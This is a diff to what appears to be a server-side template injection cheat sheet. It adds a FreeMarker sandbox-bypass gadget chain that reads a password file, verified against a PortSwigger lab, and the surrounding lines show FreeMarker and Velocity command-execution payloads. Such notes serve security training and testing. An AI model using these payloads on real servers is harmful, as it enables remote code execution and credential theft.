@@ -44,6 +44,12 @@ ${"freemarker.template.utility.Execute"?new()("id")}
 ```
 Filter-bypass build (note 14): `${(6?lower_abc+...)?new()(9?lower_abc+4?lower_abc)}`.
 
+*Hardened FreeMarker (modern `DefaultMemberAccessPolicy` / `TemplateClassResolver.SAFER_RESOLVER`)*: `?new()` is blocked for `Execute`/`ObjectConstructor`/`JythonRuntime`, AND `Class.newInstance`, `Constructor.newInstance`, `Method.invoke` are blacklisted (they render as null/missing). But the reflective LOOKUPS stay open: `getClass`, `getProtectionDomain` (`.protectionDomain`), `getClassLoader` (reach it as `...protectionDomain.classLoader` to dodge the `Class.getClassLoader` block), `loadClass`, `getMethod`, `getConstructor`. When instantiation/invoke are blocked, drop reflection and chain DIRECT method calls on live objects to a static file read (verified against the PortSwigger sandboxed-FreeMarker EXPERT lab):
+```
+${product.getClass().getProtectionDomain().getCodeSource().getLocation().toURI().resolve("/home/carlos/my_password.txt").toURL().openStream().readAllBytes()?join(" ")}
+```
+This returns the file bytes as space-separated decimal code points (convert to ASCII). The gadget uses only getters already reachable on the in-scope `product` object - no `new()`, no `newInstance`, no `invoke`. General rule: **when `newInstance`/`invoke` are blacklisted, prefer a direct-method-call chain (object -> getter -> getter -> dangerous capability) over reflective instantiation.** Map the sandbox first by probing which primitives render vs error (null/missing = blocked member; "not allowed" = resolver block).
+
 **Velocity** - `#set($x=7*7)$x`. RCE via ClassTool reflection (note 01):
 ```
 $class.inspect("java.lang.Runtime").type.getRuntime().exec("id")
